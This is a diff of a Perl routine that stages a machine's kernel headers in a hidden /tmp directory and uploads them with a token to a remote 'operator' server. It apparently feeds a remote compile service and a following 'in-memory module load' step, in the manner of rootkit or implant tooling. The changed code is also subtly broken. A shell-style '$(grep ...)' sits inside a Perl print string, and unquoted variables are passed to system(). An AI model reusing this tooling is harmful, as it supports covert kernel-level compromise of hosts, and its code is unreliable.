@@ -169,28 +169,34 @@ sub kernel_info {
 # ── header upload (optional) ─────────────────────────────────────────────────
 sub upload_headers {
     my ($kver) = @_;
-    # Ubuntu/Debian split headers: linux-headers-X.Y.Z-generic (arch-specific)
-    # symlinks into linux-headers-X.Y.Z (generic includes/scripts).
-    # tar -h (dereference) + both packages → no broken symlinks on operator side.
+    # compile_service expects the archive to unpack as build/include etc.
+    # Strategy:
+    #   1. resolve $build symlink → actual source tree (may span 2 packages)
+    #   2. cp -rL into a temp dir under the name "build" (dereferences all symlinks)
+    #   3. tar -cz -C $tmp build  →  archive has "build/" prefix compile_service wants
     my $build = "/lib/modules/$kver/build";
     die "[x] no headers at $build\n" unless -d $build;
 
-    my $kbase = $kver;  $kbase =~ s/-generic$//;
-    my @srcs;
-    # Always include the build dir (follows symlink to actual headers)
-    push @srcs, "/usr/src/linux-headers-$kver"  if -d "/usr/src/linux-headers-$kver";
-    push @srcs, "/usr/src/linux-headers-$kbase" if -d "/usr/src/linux-headers-$kbase"
-                                                 && $kbase ne $kver;
-    # CentOS/RHEL: headers live under /usr/src/kernels/
-    push @srcs, "/usr/src/kernels/$kver"         if -d "/usr/src/kernels/$kver";
-    # Fallback: just the build symlink target
-    push @srcs, $build unless @srcs;
+    # Create temp staging directory
+    my $tmp = "/tmp/.hdrstage_$$";
+    system("rm -rf $tmp; mkdir -p $tmp") == 0 or die "[x] mkdir tmp failed\n";
 
-    my $src_list = join(' ', @srcs);
-    print "[*] tarring headers ($src_list)…\n";
-    # -h: dereference all symlinks → self-contained archive, no broken links
-    my $tar = `tar -chz $src_list 2>/dev/null`;
-    die "[x] empty header tar — headers missing?\n" unless length($tar) > 1024;
+    print "[*] resolving+copying headers for $kver (this may take a minute)…\n";
+    # cp -rL follows ALL symlinks recursively — works on split Ubuntu headers
+    # and CentOS kernels/ trees alike.  Produces a self-contained real-file tree.
+    my $rc = system("cp -rL $build/. $tmp/build/ 2>/dev/null");
+    # On split Ubuntu: build/ → generic pkg, but scripts/ missing → also copy base
+    my $kbase = $kver; $kbase =~ s/-generic$//;
+    if (-d "/usr/src/linux-headers-$kbase" && $kbase ne $kver) {
+        system("cp -rLn /usr/src/linux-headers-$kbase/. $tmp/build/ 2>/dev/null");
+    }
+    die "[x] cp failed\n" unless -d "$tmp/build/include";
+
+    print "[*] tarring staged headers…\n";
+    my $tar = `tar -czf - -C $tmp build 2>/dev/null`;
+    system("rm -rf $tmp");
+    die "[x] empty header tar\n" unless length($tar) > 65536;
+
     print "[*] uploading " . length($tar) . " bytes\n";
     my ($st, $body) = http_request('POST', "$opt{server}/headers/$kver",
         body  => $tar,
@@ -198,7 +204,7 @@ sub upload_headers {
         token => $opt{token},
     );
     die "[x] header upload failed ($st): $body\n" unless $st == 200;
-    print "[+] headers uploaded\n";
+    print "[+] headers uploaded — $(grep -o 'vermagic.*' <<< $body 2>/dev/null)\n";
 }
 
 # ── in-memory module load ─────────────────────────────────────────────────────
